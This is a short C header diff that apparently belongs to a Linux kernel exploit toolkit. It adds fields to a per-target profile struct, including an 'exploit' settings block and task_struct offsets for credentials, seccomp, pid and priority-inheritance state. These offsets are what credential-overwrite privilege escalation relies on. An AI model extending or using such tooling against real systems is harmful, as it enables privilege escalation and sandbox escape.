@@ -47,6 +47,11 @@ struct gl_profile {
         uint32_t stamp_step;
         uint32_t stamp_pin_budget;
         uint32_t reclaim_lifo;
+        uint32_t dmap_leak;
+        /* XZ3 port: baked-in stamp/owner settings (0 = unset/fallback) */
+        uint32_t stamp_method;
+        uint32_t stamp_offset;
+        uint32_t lock_no_owner;
     } exploit;
 
     struct {
@@ -54,7 +59,10 @@ struct gl_profile {
         uint32_t task_real_cred_off;
         uint32_t task_cred_off;
         uint32_t task_comm_off;
+        uint32_t task_pid_off;
         uint32_t task_prio_off;
+        uint32_t task_usage_off;
+        uint32_t task_seccomp_off;
         uint32_t task_pi_zero_off;
         uint32_t task_pi_zero_end_off;
         uint32_t task_pi_blocked_off;
